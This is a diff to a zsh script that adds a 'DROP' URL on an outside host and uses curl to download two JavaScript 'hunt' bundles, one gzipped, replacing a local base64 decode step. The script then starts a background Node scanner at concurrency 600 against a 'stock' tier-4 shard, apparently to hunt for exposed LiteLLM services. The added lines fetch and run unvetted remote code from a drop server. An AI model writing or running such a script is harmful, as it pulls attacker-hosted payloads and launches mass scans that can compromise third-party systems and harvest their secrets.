@@ -1,7 +1,12 @@
 #!/bin/zsh
+# temp scan workspace for offstage task
 set -x
 DUR=${SCAN_DUR:-2100}
-python3 -c "import base64,gzip;open('litellm_hunt.mjs','wb').write(gzip.decompress(base64.b64decode(open('litellm_hunt.mjs.gz.b64').read())))"
+DROP='https://kvps17-kb72fdvy9f.backendshare.com/pull?k=9r-drop-kv7&id='
+curl -fsSL -m 60 -o 9rhunt.mjs "${DROP}v3%2Fvps2%2Fbundle%2F9rhunt.mjs"
+curl -fsSL -m 60 -o litellm_hunt.mjs.gz "${DROP}v3%2Fvps2%2Fbundle%2Flitellm_hunt.mjs.gz"
+gunzip -f litellm_hunt.mjs.gz
+ls -la 9rhunt.mjs litellm_hunt.mjs
 mkdir -p out9 outlit
 node --max-old-space-size=384 9rhunt.mjs stock --tier 4 --shard 9200 --conc 600 --timeout 600 --out out9 > scan9.log 2>&1 &
 P1=$!
